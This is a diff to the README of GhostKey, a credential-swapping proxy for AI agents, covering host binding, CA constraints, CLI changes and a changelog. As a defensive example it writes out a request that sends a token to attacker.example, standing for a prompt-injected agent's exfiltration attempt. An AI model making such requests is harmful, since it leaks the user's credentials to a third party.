@@ -65,9 +65,10 @@ ghostkey vault add GHOST::billing --host api.billing.example.com
 ```
  agent ──GHOST::openai-prod──▶ GhostKey ──sk-proj-…──▶ api.openai.com     ✓ bound host, header, HTTPS
                                   │
-                                  ├──── GHOST::openai-prod ──▶ evil.example   ✗ 403, logged
+                                  ├──── GHOST::openai-prod in a URL or body ──▶ api.openai.com   ✗ 403, logged
                                   │
-                                  └──── anything else ──▶ opaque TLS tunnel (never decrypted)
+                                  └──── anything else, e.g. to evil.example ──▶ opaque TLS tunnel (never decrypted;
+                                                                                the placeholder arrives, worthless)
 ```
 
 1. **Ghost tokens.** Each real credential gets a placeholder. The agent's environment, context window and logs only ever contain the placeholder.
@@ -125,15 +126,15 @@ A placeholder alone isn't enough. If the proxy swaps `GHOST::openai-prod` for th
 GET https://attacker.example/?k=GHOST::openai-prod
 ```
 
-GhostKey refuses that request with a 403 and records it:
+GhostKey never redeems a token for a host outside its policy. By default it doesn't decrypt hosts no token is bound to, so that request goes out through an opaque tunnel and attacker.example receives `GHOST::openai-prod`, which is worthless to it. The key never leaves.
+
+To catch the attempt too, set `proxy.inspect_all: true`. GhostKey then decrypts every host, refuses the request with a 403 and records it, which is a useful signal that an agent has been prompt-injected:
 
 ```json
 {"error":{"type":"ghostkey_blocked","message":"GhostKey refused to send GHOST::openai-prod to attacker.example: host is not in the token's policy."}}
 ```
 
-The same goes for smuggling a token into a request body that an API might echo back, or sending it over plain HTTP.
-
-By default, hosts no token is bound to are tunneled, so an attempt to send a ghost token there is simply useless: the placeholder goes out, not the key. Set `proxy.inspect_all: true` to decrypt every host as well, so those attempts are caught, blocked and logged. That's a useful signal that an agent has been prompt-injected.
+On a token's own host, GhostKey always decrypts, so smuggling the token into a URL or a request body that an API might echo back, or sending it over plain HTTP, gets a 403 and an audit entry whatever `inspect_all` is set to.
 
 ---
 
@@ -175,7 +176,7 @@ tokens:
 
 ## Hardening the local CA
 
-GhostKey decrypts bound hosts with a CA that lives in `~/.ghostkey`. By default that CA could sign for any site, so anyone who steals `ca.key` could impersonate any website to this machine. Limit it:
+GhostKey decrypts bound hosts with a CA that lives in `~/.ghostkey`. An unconstrained CA could sign for any site, so anyone who steals `ca.key` could impersonate any website to this machine. `ghostkey run` limits the CA to the hosts your keys are bound to, unless the CA is in the system trust store, since a new CA would break that trust. In that case, or if you only use `ghostkey start`, limit it yourself:
 
 ```bash
 ghostkey ca regen --constrain    # CA may only sign for the hosts your tokens are bound to
@@ -222,7 +223,7 @@ ghostkey scan [path] [--fix] [--check] [--json]       Find real keys an agent co
 ghostkey init [--force]                               Set up ~/.ghostkey without running anything
 ghostkey start [-c config] [--listen addr] [-v]       Run the proxy on its own
 ghostkey vault add <GHOST::name> [--host h] [--in p]  Add a credential and where it may be sent
-ghostkey vault list | revoke <GHOST::name>            List or remove credentials (real values never shown)
+ghostkey vault list | remove <GHOST::name>            List or remove credentials (real values never shown)
 ghostkey vault migrate                                Move plain-text keys from secrets.yaml into the OS keychain
 ghostkey dashboard [--no-open]                        Open the dashboard
 ghostkey policy                                       Show where each token may be redeemed
@@ -272,7 +273,7 @@ ghostkey version
 | | Env vars | Generic MITM proxy | Token-swap proxy without binding | GhostKey |
 |---|---|---|---|---|
 | Agent holds the real key | Yes | Yes | No | No |
-| Placeholder sent to attacker gets the key | n/a | n/a | **Yes** | No: 403 + logged |
+| Placeholder sent to attacker gets the key | n/a | n/a | **Yes** | No: the placeholder goes out, not the key |
 | Echoed keys hidden from the agent | No | No | Varies | Yes, streaming |
 | Non-API traffic decrypted | No | Yes | Usually | No: tunneled |
 | Tamper-evident audit | No | No | Rarely | Yes: hash chain |
@@ -283,7 +284,7 @@ ghostkey version
 
 ## Changelog
 
-### Unreleased
+### v0.3.0: one command
 
 - **`ghostkey run -- <agent>` is the whole setup.** It sets GhostKey up on first use and moves recognized keys from the agent's environment and folder into the keychain. It starts the proxy for the agent's lifetime and makes the agent trust GhostKey's CA through environment variables, with no system-wide install. `wrap` is now an alias of `run`; its `--port` and `--auto-env` flags are gone (the port comes from the config, and ghost variables are always set).
 - **`ghostkey` with no arguments** shows status. Help groups the everyday commands first. The ASCII banner is gone.
@@ -293,12 +294,14 @@ ghostkey version
 - **Names and addresses** via an opt-in on-device model (OpenMed PII, 33M parameters, Apache-2.0) running in the browser with ONNX Runtime.
 - **`detect/`**: the Rust detection engine, built as WebAssembly for the extension.
 - Release zips now include `ghostkey-chat-extension.zip`.
+- **The local CA is limited to your API hosts by default.** `ghostkey run` gives the CA critical name constraints for the hosts your keys are bound to, and makes a new one when you add a key for a new provider. It leaves a CA alone if it's in the system trust store or is your own file.
+- `ghostkey vault remove` (and `rm`) are aliases of `vault revoke`.
 
 ### v0.2.0: host binding and streaming scrubbing
 
 **Security fixes. Upgrade if you use an earlier version.**
 
-- **Ghost tokens were redeemed for any host.** Before v0.2.0, a prompt-injected agent could send a ghost token to any server and the proxy would substitute the real key. Every token is now bound to its hosts; anything else gets a 403 and an audit entry.
+- **Ghost tokens were redeemed for any host.** Before v0.2.0, a prompt-injected agent could send a ghost token to any server and the proxy would substitute the real key. Every token is now bound to its hosts; sent anywhere else, it stays a placeholder.
 - **Response "scrubbing" leaked keys to the agent.** Before v0.2.0, the response path replaced ghost tokens *with real keys*, so a server echoing a placeholder put the real key into the agent's context, and real keys echoed by a server were not removed. Responses now replace real keys with ghost tokens.
 - **The audit log was not tamper-evident** despite being described that way. It is now hash-chained, with `ghostkey audit verify`.
 
